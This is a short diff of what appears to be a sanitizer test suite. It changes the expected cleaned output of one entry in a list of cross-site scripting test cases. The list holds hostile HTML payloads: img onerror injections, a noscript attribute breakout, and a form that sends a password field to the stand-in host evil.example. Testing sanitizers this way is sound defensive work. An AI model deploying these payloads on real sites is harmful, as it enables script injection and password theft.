@@ -34,7 +34,7 @@ const ATTACKS: ReadonlyArray<readonly [markup: string, left: string]> = [
 	],
 	[
 		'<form action="https://evil.example"><input name="password" autofocus onfocus=hit()><button>x</button></form>y',
-		'<div></div>y'
+		'<div>x</div>y'
 	],
 	['<noscript><p title="</noscript><img src=x onerror=hit()>">', NOTHING],
 	['<template><img src=x onerror=hit()></template>', NOTHING],
